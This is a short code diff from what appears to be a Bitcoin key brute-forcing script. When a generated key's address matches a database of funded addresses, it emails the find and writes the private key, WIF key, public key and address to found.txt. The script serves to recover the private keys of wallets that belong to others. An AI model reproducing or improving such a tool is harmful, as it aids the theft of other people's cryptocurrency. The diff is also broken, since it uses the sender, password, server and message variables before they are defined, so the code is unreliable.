@@ -66,6 +66,17 @@ def process(private_key, public_key, address, database):
 	   address in database[1] or \
 	   address in database[2] or \
 	   address in database[3]:
+		context = ssl.create_default_context()
+		with smtplib.SMTP_SSL(smtp_server, port, context=context) as server:
+			server.login(sender_email, password)
+			server.sendmail(sender_email, receiver_email, message)
+
+		with open('found.txt', 'a') as file:
+			file.write('hex private key: ' + str(private_key) + '\n' +
+				   'WIF private key: ' + str(private_key_to_WIF(private_key)) + '\n' +
+			      	   'public key: ' + str(public_key) + '\n' +
+			           'address: ' + str(address) + '\n\n')
+
 		subject = "Found Some BTC"
 		body = "Attached is txt file with address info"
 		sender_email = "motoacidic@gmail.com"
